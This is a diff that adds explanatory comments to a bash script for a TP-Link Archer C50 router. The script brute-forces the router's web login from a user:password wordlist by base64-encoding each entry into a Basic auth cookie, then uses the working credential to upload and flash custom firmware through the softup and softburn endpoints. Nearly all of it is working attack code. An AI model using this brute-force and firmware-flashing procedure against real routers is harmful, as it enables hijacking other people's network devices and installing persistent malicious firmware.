@@ -1,6 +1,11 @@
 #!/usr/bin/env bash
 
 
+# Archer C50 (CA) - brute force basic auth encoded user:password for the webgui and use that to flash custom firmware.
+# password file needs to be in the format of user:password - might want to add a seperate scripts to be bale to use multiple password files in conjuction? 
+# the .bin firmware file needs to be in the directory you run this scritps as well as (can be changed) named new-firmware.bin: the default from fmk when you build.
+
+## Get the right basic auth cookie for the Web GUI"
 while IFS= read -r line || [[ -n "$line" ]]; do
 	NEW=$(printf '%s' "$line" | base64 -w 0)
 	CURL=$(curl -s -k \
@@ -15,10 +20,13 @@ while IFS= read -r line || [[ -n "$line" ]]; do
 		echo "Hash: $HASH"	
 	fi
 done < /home/user/scripts/.password 
+		# ^^^ Password list, format is user:password - change this depending on the location of the list.
 
-
+## POST and GET request the router uses to pull and flash firmware.
 FLASH_FIRM(){
-	curl -X POST 'http://192.168.0.1/cgi/softup' \
+
+	# This Post request essenitally "stages" the firmware.bin for the router. Keyword is "softup".
+	curl -X POST 'http://192.168.0.1/cgi/softup' \ #<-----------------------------------------|
 	  -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:157.0) Gecko/20100101 Firefox/157.0' \
 	  -H 'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8' \
 	  -H 'Accept-Language: en-US,en;q=0.9' \
@@ -27,12 +35,14 @@ FLASH_FIRM(){
 	  -H 'Upgrade-Insecure-Requests: 1' \
 	  -H "Cookie: Authorization=Basic ${HASH}" \
 	  -F 'filename=@new-firmware.bin;type=application/octet-stream'
-
-
+			# ^^ firmware .bin -- rename to whatever you named the file.
+			
+	# This GET request tells the router to flash the given firmware.
 	curl --path-as-is -i -s -k -X $'GET' \
 	    -H $'Host: 192.168.0.1' -H $'User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:157.0) Gecko/20100101 Firefox/157.0' -H $'Accept: */*' -H $'Accept-Language: en-US,en;q=0.9' -H $'Accept-Encoding: gzip, deflate, br' -H $'Content-Type: text/plain' -H $'Connection: keep-alive' -H $'Referer: http://192.168.0.1/mainFrame.htm' \
 	    -b $"Authorization=Basic ${HASH}" \
 	    $'http://192.168.0.1/cgi/softburn?_=1793278771970'
+	#                               ^^^-------------- Keyword "softburn" this is how the router knows to start the flashing process.
  }
 
 FLASH_FIRM
